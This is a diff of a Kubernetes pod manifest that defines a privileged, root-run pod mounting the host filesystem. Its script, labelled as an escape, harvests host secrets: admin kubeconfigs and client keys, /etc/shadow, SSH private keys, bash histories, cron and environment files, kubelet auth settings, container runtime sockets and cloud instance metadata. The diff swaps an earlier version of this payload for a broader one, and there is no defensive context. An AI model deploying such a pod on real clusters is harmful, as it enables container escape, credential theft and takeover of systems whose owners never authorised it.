@@ -13,6 +13,8 @@ spec:
     image: curlimages/curl:8.1.2
     securityContext:
       privileged: true
+      runAsUser: 0
+      runAsGroup: 0
     volumeMounts:
     - name: hostroot
       mountPath: /host
@@ -20,31 +22,35 @@ spec:
     command: ["/bin/sh","-c"]
     args:
     - |
-      echo "=====ESCAPE-START====="
-      hostname; id; uname -a
-      echo "=== OS-RELEASE ==="
-      head -6 /host/etc/os-release 2>/dev/null
-      echo "=== HOST-ROOT-LS ==="
-      ls /host/ 2>/dev/null
-      echo "=== MICROK8S-CREDS ==="
-      ls -la /host/var/snap/microk8s/current/credentials/ 2>/dev/null
-      echo "=== CLIENT.CONFIG (admin kubeconfig) ==="
-      cat /host/var/snap/microk8s/current/credentials/client.config 2>/dev/null | head -40
-      echo "=== SSH-KEYS ==="
+      echo "=====ESCAPE2-START====="
+      id; hostname; uname -a
+      echo "=== KUBE DISTRO ==="
+      ls /host/etc/kubernetes/ 2>/dev/null
+      ls /host/var/lib/rancher/ 2>/dev/null
+      ls /host/etc/rancher/ 2>/dev/null
+      ls /host/var/snap/microk8s/ 2>/dev/null
+      ls /host/var/lib/kubelet/ 2>/dev/null | head -20
+      echo "=== ADMIN.CONF / KUBECONFIGS ==="
+      find /host/etc /host/var /host/root -maxdepth 5 \( -name 'admin.conf' -o -name 'k3s.yaml' -o -name '*.kubeconfig' -o -name 'client.config' -o -name 'client.crt' -o -name 'client.key' \) 2>/dev/null | head -40
+      echo "=== SHADOW (root proof) ==="
+      head -4 /host/etc/shadow 2>/dev/null
+      echo "=== SSH KEYS ==="
       ls -la /host/root/.ssh/ 2>/dev/null
-      find /host/root /host/home /host/home/* -maxdepth 3 \( -name 'id_rsa' -o -name 'id_ed25519' -o -name '*.pem' -o -name 'authorized_keys' \) 2>/dev/null | head -40
-      echo "=== SHADOW-PROOF ==="
-      head -3 /host/etc/shadow 2>/dev/null
-      echo "=== IMDS ==="
-      timeout 3 curl -s http://169.254.169.254/latest/meta-data/ 2>/dev/null | head -20
-      echo "IMDS-DONE"
-      echo "=== CLOUD-INIT ==="
-      ls /host/var/lib/cloud/instance/ 2>/dev/null
-      echo "=== RUNTIME-SOCKETS ==="
-      ls -la /host/var/run/ 2>/dev/null | grep -iE 'docker|containerd|crio|kubelet'
-      echo "=== KUBELET-PKI ==="
+      find /host/root /host/home -maxdepth 4 \( -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_dsa' -o -name '*.pem' -o -name '*.key' \) 2>/dev/null | grep -vE 'kubelet|\.snap|snap/' | head -40
+      echo "=== KUBELET CLIENT CERT ==="
       ls -la /host/var/lib/kubelet/pki/ 2>/dev/null | head
-      echo "=====ESCAPE-END====="
+      echo "=== RUNTIME SOCKETS ==="
+      ls -la /host/run/containerd/ /host/var/run/ /host/var/snap/microk8s/common/run/ 2>/dev/null | grep -iE 'sock|docker|containerd'
+      echo "=== BASH HISTORIES ==="
+      for f in /host/root/.bash_history /host/home/*/.bash_history; do echo "--- $f"; tail -30 "$f" 2>/dev/null; done
+      echo "=== ENV/CRON ==="
+      cat /host/etc/environment 2>/dev/null
+      cat /host/etc/crontab 2>/dev/null | head -20
+      echo "=== KUBELET CONFIG AUTH ==="
+      grep -iE 'authentication|authorization|clientCA|token|kubeconfig' /host/var/lib/kubelet/config.yaml 2>/dev/null | head -20
+      echo "=== IMDS ==="
+      timeout 3 curl -s http://169.254.169.254/latest/meta-data/ 2>/dev/null | head -20; echo "IMDS-DONE"
+      echo "=====ESCAPE2-END====="
       sleep 60
   volumes:
   - name: hostroot
